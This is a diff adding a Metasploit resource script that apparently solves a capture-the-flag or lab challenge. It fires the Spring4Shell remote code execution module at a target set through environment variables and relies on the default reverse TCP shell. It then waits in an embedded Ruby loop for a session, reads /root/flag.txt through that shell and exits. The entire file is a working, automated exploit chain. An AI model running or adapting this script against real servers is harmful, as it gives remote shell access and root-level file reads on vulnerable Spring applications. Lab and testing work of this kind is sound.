@@ -1,0 +1,30 @@
+use exploit/multi/http/spring_framework_rce_spring4shell
+set RHOSTS <%= ENV['TARGET_IP'] %>
+set RPORT <%= ENV['TARGET_PORT'] %>
+set TARGETURI /
+
+# Remove manual payload overrides to allow the module to default safely
+# The default generic/shell_reverse_tcp works seamlessly
+
+# Run the exploit as a background thread
+run -j
+
+# Tomcat logging changes require patience. Wait up to 30 seconds for the JSP trigger.
+<ruby>
+30.times do
+  break if framework.sessions.length > 0
+  sleep 1
+end
+</ruby>
+
+# Short handshake pause to ensure the terminal pipeline opens fully
+sleep 3
+
+# Pass the flag file read command directly to the open stream session
+sessions -c "cat /root/flag.txt" -i 1
+
+# Short pause to ensure the terminal output registers inside the automated stream log
+sleep 2
+
+# Shut down the environment and exit with code 0
+exit -y
